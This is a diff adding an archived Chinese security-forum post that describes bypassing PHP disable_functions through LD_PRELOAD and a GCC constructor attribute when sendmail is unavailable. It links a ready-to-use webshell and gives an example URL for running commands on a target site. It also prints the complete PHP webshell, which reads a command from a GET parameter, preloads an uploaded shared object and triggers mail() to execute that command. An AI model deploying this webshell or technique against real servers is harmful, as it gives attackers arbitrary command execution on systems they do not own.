@@ -1,0 +1,162 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>无 sendmail 环境下突破 disable_functions 执行命令</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>无 sendmail 环境下突破 disable_functions 执行命令</h1>
+
+<div class="meta">
+
+作者：yangyangwithgnu
+
+<br>
+
+发布时间：2018-12-21 10:55:04
+
+<br>
+
+浏览：6475
+
+&nbsp;&nbsp;
+
+评论：26
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">无 sendmail 环境下突破 disable_functions 执行命令</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-12-21 10:55:04</span>
+<span class="meta_comments"><a href="articles-49115.html#comments">26</a></span>
+                        <span class="meta_author"><a href="members-profile-12563.html" title="yangyangwithgnu" rel="author" class="article-meta-data"><i class="fa fa-user"></i>yangyangwithgnu</a></span>
+                        <span class="meta_eyes">6475</span>
+                        <span class="meta_thumbs_up">19</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+遇到用 disable_functions 指示器禁用了所有命令执行函数的站点，借助环境变量 LD_PRELOAD 劫持 /usr/sbin/sendmail 中的系统函数 getuid()，从而不借助 PHP 的各类命令执行函数（如 exec()、system()、dl() 等等）执行系统命令，屡试不爽。<br>
+<br>
+最近实战中遇到一个站，同样无法执行命令：<br>
+<p align="center"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18122110532fd511b8a408582f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18122110532fd511b8a408582f.png" class="size-full visible animated" width="480px"></a></div><p></p><br>
+disable_functions 禁用命令执行函数：<br>
+<p align="center"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181221105359577fac7e35fac0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181221105359577fac7e35fac0.png" class="size-full visible animated" width="480px"></a></div><p></p><br>
+同时，还禁用了 sendmail，导致之前的惯用法失效：<br>
+<p align="center"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812211053d4ac84d9f7a27b52.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812211053d4ac84d9f7a27b52.png" class="size-full visible animated" width="480px"></a></div><p></p><br>
+<br>
+琢磨了几天，找到一种不依赖 sendmail 的手法：GCC 支持 C 语言规范扩展 __attribute__((constructor))，让我可以劫持共享对象（或者说，拦劫加载共享对象这一动作），不用劫持某一具体函数，实现执行系统命令。<br>
+<br>
+开箱即用的 webshell 位于 <a href="https://github.com/yangyangwithgnu/bypass_disablefunc_via_LD_PRELOAD" target="_blank">https://github.com/yangyangwithgnu/bypass_disablefunc_via_LD_PRELOAD</a>，包括两个关键文件，bypass_disablefunc.php 和 bypass_disablefunc_x64.so。想法把他两上传至目标，访问<div class="quote"><blockquote>http://site.com/bypass_disablefunc.php?cmd=pwd&amp;outpath=/tmp/xx&amp;sopath=/var/www/bypass_disablefunc_x64.so</blockquote></div>即可执行系统命令：<br>
+<p align="center"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812211053ca2c5ea8f4a32a56.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812211053ca2c5ea8f4a32a56.png" class="size-full visible animated" width="480px"></a></div><p></p><div id="code0"><pre><code>&lt;?php<br>
+&nbsp; &nbsp; echo "&lt;p&gt; &lt;b&gt;example&lt;/b&gt;: http://site.com/bypass_disablefunc.php?cmd=pwd&amp;outpath=/tmp/xx&amp;sopath=/var/www/bypass_disablefunc_x64.so &lt;/p&gt;";<br>
+&nbsp; &nbsp; $cmd = $_GET["cmd"];<br>
+&nbsp; &nbsp; $out_path = $_GET["outpath"];<br>
+&nbsp; &nbsp; $evil_cmdline = $cmd . " &gt; " . $out_path . " 2&gt;&amp;1";<br>
+&nbsp; &nbsp; echo "&lt;p&gt; &lt;b&gt;cmdline&lt;/b&gt;: " . $evil_cmdline . "&lt;/p&gt;";<br>
+&nbsp; &nbsp; putenv("EVIL_CMDLINE=" . $evil_cmdline);<br>
+&nbsp; &nbsp; $so_path = $_GET["sopath"];<br>
+&nbsp; &nbsp; putenv("LD_PRELOAD=" . $so_path);<br>
+&nbsp; &nbsp; mail("", "", "", "");<br>
+&nbsp; &nbsp; echo "&lt;p&gt; &lt;b&gt;output&lt;/b&gt;: &lt;br /&gt;" . nl2br(file_get_contents($out_path)) . "&lt;/p&gt;"; <br>
+&nbsp; &nbsp; unlink($out_path);<br>
+?&gt;</code></pre></div><br>
+<br>
+TCV: 1</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/25/63_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12563.html"><span>yangyangwithgnu</span></a><span class="posts">1篇文章</span><span class="posts">37篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><a href="https://yangyangwithgnu.github.io/" target="_blank">https://yangyangwithgnu.github.io/</a></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
